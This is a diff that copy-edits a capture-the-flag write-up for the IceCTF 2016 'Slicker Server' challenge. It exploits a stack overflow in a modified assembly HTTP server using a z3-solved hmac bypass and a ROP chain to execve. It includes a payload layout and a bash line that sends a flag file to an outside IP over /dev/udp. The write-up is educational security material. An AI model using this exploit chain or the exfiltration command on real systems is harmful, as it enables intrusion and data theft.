@@ -4,19 +4,19 @@ title: IceCTF 2016 - Slicker Server - pwn300 - writeup
 
 Hi,
   
-Well, my team Pwnium finished #4th in this CTF. 
-We missed only one Stego task. The CTF was great and a lot of original tasks have been proposed.
-I decided to make a writeup for  **Slickerserver** task in pwn category since it was the hardest one and worthed 300 points.
+Well, my team Pwnium finished #4 in this CTF. 
+We missed only one Stego task. The CTF was great, and it had a lot of original tasks.
+I decided to make a writeup for the **Slickerserver** task in the pwn category, since it was the hardest one and was worth 300 points.
 
-In this task we were given a binary file named asmttpd (referring to https://github.com/nemasu/asmttpd) which is a HTTP server for Linux written in assembly.
+In this task we were given a binary file named asmttpd (referring to https://github.com/nemasu/asmttpd), which is an HTTP server for Linux written in assembly.
 
-The source code was modified to add a kind of backdoor which leaves a buffer overlow vulnerability. To exploit the vulnerability you have to satisfy certain condition in a hmac function to take control over the program.
+The source code was modified to add a kind of backdoor, which leaves a buffer overflow vulnerability. To exploit the vulnerability, you have to satisfy a certain condition in an hmac function to take control over the program.
 
 Let's start analyzing the binary.
 
-When you import the binary into IDApro, you can easily figure out that the program uses system calls instead of libraries in order to do networking, threading and file system operation stuff.
+When you import the binary into IDA Pro, you can easily figure out that the program uses system calls instead of libraries for networking, threading and file system operations.
 
-The program sets up the webroot directory specified as argument then it starts listening for incoming connections in port 6601. For each accepted client a  **worker_thread** is created.
+The program sets up the webroot directory specified as argument, then it starts listening for incoming connections on port 6601. For each accepted client a **worker_thread** is created.
 
 <!--more-->
 
@@ -55,17 +55,17 @@ The program sets up the webroot directory specified as argument then it starts l
 
 ```
 
-The worker allocates  **1512** bytes in stack but it accepts up to  **1520** bytes. Obviously, a stack-based buffer overflow can be triggered and exploited here.
+The worker allocates **1512** bytes on the stack, but it accepts up to **1520** bytes. Obviously, a stack-based buffer overflow can be triggered and exploited here.
 
-when the overflow occurs, it is detected by the program at 0x4011C7,0x4011CB and hmac function is called accordingly 0x4011D4.
+When the overflow occurs, it is detected by the program at 0x4011C7 and 0x4011CB, and the hmac function is called accordingly at 0x4011D4.
 
-Given an input (1512 bytes length), the function computes a hash value that serves as the address to jump to later. 0x4011E3
+Given an input (1512 bytes long), the function computes a hash value that serves as the address to jump to later, at 0x4011E3.
 
-So if you want to take control over the program and let it jump to a specific address you have to provide the correct input to hmac function to get the address.
+So if you want to take control over the program and make it jump to a specific address, you have to provide the correct input to the hmac function to get that address.
 
 The next step is to reverse engineer the hmac function.
 
-This is the implementation of hmac function that I reversed and wrote in python.
+This is the implementation of the hmac function, which I reversed and wrote in Python.
 
 ```python
 import struct
@@ -109,13 +109,13 @@ def hmac(rdi):
         return result
 ```
 
-The result depends mainly on 3 parameters. The result of xoring the input (8 bytes / block), 8 bytes starting from 1496 and last 8 bytes. I named these parameters  **xor**,  **p1**,  **p2** respectively.
+The result depends mainly on 3 parameters: the result of XORing the input (8 bytes / block), the 8 bytes starting from 1496, and the last 8 bytes. I named these parameters **xor**, **p1** and **p2** respectively.
 
-To find a wanted input I used  **z3** theorem prover. To make solving easier, I tried to make xoring the input gives 0 and p2 = 0. Now I need to find the values of xor and p1 which give me the desired return address.  
+To find a suitable input I used the **z3** theorem prover. To make solving easier, I tried to make XORing the input give 0 and set p2 = 0. Now I need to find the values of xor and p1 which give me the desired return address.  
 
-I fixed the desired return address as 0x400e97 which is the address of the first gadget of my rop chain.
+I fixed the desired return address as 0x400e97, which is the address of the first gadget of my ROP chain.
 
-Following is the code of my solver:
+The following is the code of my solver:
 
 ```python
 from z3 import *
@@ -170,9 +170,9 @@ if __name__ == "__main__":
 
 ```
 
-Here I spent long time waiting for the result and trying to simplify the equation of the solver. But finally I noticed that Z3py's right-shift BitVec operator appears to do arithmetic shifts! This took a LONG time to track down and then I fixed it by replacing it with  **LShR** (Logical Shift Right).
+Here I spent a long time waiting for the result and trying to simplify the solver's equation. But finally I noticed that Z3py's right-shift BitVec operator appears to do arithmetic shifts! This took a LONG time to track down, and then I fixed it by replacing it with **LShR** (Logical Shift Right).
 
-Few minutes after running the solver scipt I got a result.
+A few minutes after running the solver script, I got a result.
 
 ```python
 [
@@ -181,7 +181,7 @@ p1 = 6243103394520245037
 ]
 ```
 
-This means that xoring my input must give  **8084123859080867570** and long value at position 1496 must be equal to  **6243103394520245037.**
+This means that XORing my input must give **8084123859080867570** and the long value at position 1496 must be equal to **6243103394520245037.**
 
  
 My payload format is the following:
@@ -190,9 +190,9 @@ My payload format is the following:
 payload = (ropchain+ "\x00" * (736 - len(ropchain)))*2 + pack("<Q",xor) + pack("<Q",xor ^ p1) + pack("<Q",xor) + pack("<Q",p1) + pack("<Q",p2)
 ```
 
-Now it is time to construct a  **ROP** chain which execute execve syscall. Note here that  **ASLR** is disabled on server.
+Now it is time to construct a **ROP** chain which executes the execve syscall. Note here that **ASLR** is disabled on the server.
 
-While building the ropchain you must take into consideration that there is another check to bypass. This check is done before triggering the syscall.
+While building the ROP chain, you must take into consideration that there is another check to bypass. This check is done before triggering the syscall.
 
 ```assembly
 .text:00000000004011D9                 mov     r15, 0FFFFFFFFDEADDEADh
@@ -203,11 +203,11 @@ While building the ropchain you must take into consideration that there is anoth
 .text:0000000000400ED4                 nop
 ```
 
-My ropchain opens a shell in remote server. I tried to play with file descriptor to redirect the stdin and stdout to the active connection but finally I decided to make it execute  **/bin/bash**  with any command passed as argument. This was practical since netcat was disabled in addition to other networking features.
+My ROP chain opens a shell on the remote server. I tried to play with file descriptors to redirect stdin and stdout to the active connection, but finally I decided to make it execute **/bin/bash** with any command passed as argument. This was practical since netcat was disabled, in addition to other networking features.
 
-Assuming that the flag is in the same folder as the binary.
+I assumed that the flag was in the same folder as the binary.
 
-The command to execute to get the flag is
+The command to execute to get the flag is:
 
 ```bash
 bash -c "cat flag.txt > /dev/udp/164.132.103.207/53"
@@ -281,7 +281,7 @@ print payload
 ```
 
 
-Finally I run the exploit and the flag is received in my server.
+Finally, I ran the exploit and the flag was received on my server.
 
 ```bash
 root@maro-vm:~# nc -lu 53
@@ -290,7 +290,7 @@ IceCTF{m4ster1ng_the_4rt_of_f1x3d_p0ints}
 ```
 
   
-The task can be solved in many other ways. Such overriding the web_root value, reading a file from the server and returning back the content over the active client connection.
+The task can be solved in many other ways, such as overriding the web_root value, or reading a file from the server and returning its content over the active client connection.
 
 
 That's all
